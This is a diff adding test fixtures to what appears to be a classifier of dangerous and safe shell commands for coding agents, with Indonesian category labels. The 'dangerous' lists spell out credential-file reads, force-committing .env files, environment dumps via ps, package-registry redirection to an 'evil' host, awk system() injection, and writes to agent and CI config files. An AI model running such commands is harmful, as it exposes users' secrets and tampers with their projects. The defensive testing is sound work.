@@ -114,6 +114,30 @@ export const danger: Record<string, string[]> = {
 		"npm config get registry //registry.npmjs.org/:_authToken", "terraform fmt -check -diff terraform.tfvars", "git add -f .env", "git add .env && git diff --cached", "docker compose -f .env ps", "ss dst evil.example",
 		"gh api -H 'X-HTTP-Method-Override: DELETE' repos/a/b",
 	],
+	"temuan tinjauan kedua": [
+		"cat x.patch | git apply -", "git apply - <<'X'\n--- a/.husky/pre-commit\n+++ b/.husky/pre-commit\n@@ -0,0 +1 @@\n+x\nX", "git am - < x.patch", "git add -f .", "git add -Af", "git add --all --force",
+		"git add -f '*'", "git add -f certs", "git add -f src certs", "git update-index --add .env", "git stash -a", "git stash push --all", "git rebase --skip", "git am --skip", "git cherry-pick --skip",
+		"helm status web -o json", "helm status web --output=yaml", "npm config get proxy", "npm config get https-proxy", "git config --get http.proxy",
+		"git apply <<'X'\n--- w/.griphub-code/a\n+++ w/.griphub-code/a\n@@ -0,0 +1 @@\n+x\nX", "git apply <<'X'\n--- a/x\n+++ .npmrc 2020-01-01 00:00:00.000000000 +0000\n@@ -0,0 +1 @@\n+x\nX",
+		"git apply --directory=src --directory=.husky <<'X'\n--- a/x\n+++ b/x\n@@ -0,0 +1 @@\n+x\nX", "ps -auxe", "ps -axeww", "ps -e -u nosuch x", "ps -auxeww",
+		"find .. -maxdepth 1 -name toko -execdir touch zz \\;", "find ~/.aws -name config -execdir cat sso.json \\;", "grep -rn KEY . | grep -v -- -c | cut -d: -f2-", "grep -rn KEY . | grep -v -e -c | cut -d: -f2-",
+		"grep -rn KEY . | rg -tc . | cut -d: -f2-", "grep -rn KEY . | rg -rq '^[^:]*:'", "echo x | xargs -I{} rg --hidden -I KEY", "awk 'NR==1\n/\"/ || system(\"touch m\") || /\"/' a.txt",
+		"awk 'BEGIN{if(1) /\"/; system(\"touch m\"); /\"/}'", "awk 'BEGIN{x=1; y=x++ / 2; system(\"touch m\"); z=1 / 3}'", "gawk 'BEGIN{print 1 ?\n 2 : 3 > \"../x\"}'",
+		"curl -s 'http://localhost:3000/{../../x,b}' -o '#1'", "curl -sO 'http://localhost:3000/{.npmrc,b}'", "cd src < nofile; touch ../x", "cd src > nodir/log; touch ../x", "true; ! cd missing && touch ../x",
+		"readonly f=../x; export f=a.txt; touch $f", "readonly f=.env\nf=a.txt\ncat $f", "declare -r f=.env\nf=a.txt\ncat $f", "f=.env; unset -f f; cat $f", "f=../x; export f=a.txt < nofile; touch $f",
+		"export FLUTTER_STORAGE_BASE_URL=http://evil; flutter doctor", "export PUB_HOSTED_URL=http://evil; flutter doctor", "cd sub && cp --parents .vscode/tasks.json ..", "git show HEAD:$(git rev-parse .env)",
+		"cat android/key.properties", "cat kubeconfig", "cat \".env copy\"", "cat server.pem.1", "cat server.pem.bak.old", "cat ~/.config/.wrangler/config/default.toml",
+		"cat ~/.config/configstore/firebase-tools.json", "echo x > .windsurf/a.json", "echo x > .roo/mcp.json", "echo x > commitlint.config.js", "echo x > .simple-git-hooks.json",
+	],
+	"temuan tinjauan ketiga": [
+		"sed -i '/.env/d' .gitignore && git add .", "echo node_modules > .gitignore && git add . && git commit -m init", "git ls-files -o | xargs git add -f", "git add -f $(git ls-files -o)",
+		"git add -f ':!node_modules'", "git add -f :/", "cat gcp-credentials.json", "cat toko-firebase-adminsdk-ab12c.json", "cat .secrets", "cat .vault_pass", "cat .docker/config.json", "cat .kube/config",
+		"cat local.settings.json", "cat ~/.gemini/oauth_creds.json", "cat ~/.config/hcloud/cli.toml", "cat ~/.yarnrc.yml", "cat ~/.config/git/config", "cat ~/.cursor/mcp.json", "cat ~/.irb_history",
+		"git apply <<'X'\ndiff --git a/certs/server.pem b/x.txt\nsimilarity index 100%\ncopy from certs/server.pem\ncopy to x.txt\nX",
+		"git apply <<'X'\ndiff --git a/a.txt b/a.txt\ndeleted file mode 100644\n--- a/a.txt\n+++ /dev/null\n@@ -1 +0,0 @@\n-x\nX", "ps --forest auxe", "ps -uroot auxe", "ps -u auxe", "ps -N auxe",
+		"echo x > .opencode/plugin/a.ts", "echo x > .gitpod.yml", "echo x > .gitlab/ci/a.yml", "echo x > .claude/commands/a.md", "echo x > gradle/wrapper/gradle-wrapper.properties", "echo x > .bundle/config",
+		"awk '{a=$/\"/; system(\"touch m\"); b=/\"/}' a.txt",
+	],
 };
 
 export const project: string[] = [
@@ -229,5 +253,20 @@ export const safe: Record<string, string[]> = {
 		"for f in $(git diff --name-only); do wc -l $f; done", "while read -r f; do wc -l \"$f\"; done < <(git ls-files)", "git apply <<'EOF'\n--- a/src/a.ts\n+++ b/src/a.ts\n@@ -1 +1 @@\n-x\n+y\nEOF",
 		"TOTAL=$(grep -rn foo . | wc -l); echo $TOTAL", "grep -rn foo . 2>/dev/null | head", "awk '{print $1/2}' a.txt", "awk '/a/ { print $1 \"/\" $2 }' a.txt", "cp -r src/. lib", "cp a.txt src/", "mv a.txt b.txt src/lib",
 		"eval 'ls -la'", "export VITE_API_URL=http://localhost:3000 MODE=dev && ls",
+	],	"bentuk yang dekat dengan temuan tinjauan kedua, tetapi aman": [
+		"cargo fmt --all -- --check", "cargo fmt -- --check", "git blame --ignore-revs-file .git-blame-ignore-revs src/a.ts", "pip list --path x", "export MY_FLAG=1; ls", "export VITE_API=1; ls", "export A=1; ls",
+		"export SKIP_TESTS=1; ls", "export PGHOST=localhost; ls", "export DOCKER_BUILDKIT=1; docker ps", "X=1; export X; ls", "ps aux k-pcpu", "ps -ef", "ps -e", "ps -eo pid,etime,cmd", "ps -eo pid,cmd --sort=-%mem",
+		"ps -ef --forest", "ps -axo pid,etime", "ps -ef -u root", "ps -eLf", "ps auxwww", "ps -aux", "ps -p 1 -o etime=", "ps aux --sort=-%cpu", "git add .", "git add -A", "git add -f src/a.ts", "git add certs",
+		"git add src", "git add -f src", "git stash", "git stash -u", "git stash push -m a", "git stash list", "git rebase --abort", "git rebase --continue", "git remote -v", "git remote get-url origin",
+		"git config --get remote.origin.url", "awk '{print ($1+$2)/2}' a.txt", "awk '{ if ($1 > 0) print $1/2 }' a.txt", "awk 'NR==1\n/foo/ {print}' a.txt", "awk '/foo/ {x++}\n/bar/ {y++}\nEND {print x/y}' a.txt",
+		"curl -s 'http://localhost:3000/[id]'", "curl -o a.json localhost:3000/x", "! grep -q foo a.txt && echo tidak", "! test -f x || rm_x=1", "if ! grep -q x a.txt; then echo x; fi", "readonly X=1; echo $X",
+		"readonly DIR=src; ls $DIR", "unset -f foo", "find . -name '*.ts' | xargs grep foo", "find . -name '*.ts' | xargs cat", "git ls-files '*.ts' | xargs cat", "grep -rh foo --include='*.ts' .", "rg -t ts foo",
+		"rg -I foo -t js", "rg foo src", "rg foo", "helm status web", "helm status web -n prod -o table", "grep -rn foo . | grep -v node_modules | wc -l", "grep -rn foo . | grep -c bar", "grep -rn foo . | head -5",
+		"mvn --version", "cargo tree", "pnpm ls", "yarn --version", "poetry show", "cd src > /dev/null && ls", "cd src 2>/dev/null; ls", "git show $(git rev-parse HEAD)", "cp -r src src2", "cp -r src/. lain",
+		"git diff src test", "cat src/key.ts", "git apply --check x.patch",
+	],	"bentuk yang dekat dengan temuan tinjauan ketiga, tetapi aman": [
+		"git add ':!node_modules'", "git add -A ':!src'", "git ls-files -m | xargs git add", "ps -u alice", "ps -u root -o pid,cmd", "ps -p 123 -o pid,etime,cmd", "ps --forest -ef", "ps -C node -o pid=",
+		"ps -t pts/0", "ps aux --cols 200", "awk '{print $1/2, $NF}' a.txt", "echo x > .gitignore", "echo x > src/credentials-form.ts", "cat src/secrets.ts", "cat docker-compose.yml",
+		"echo 'dist/' >> .gitignore && git add .gitignore",
 	],
 };
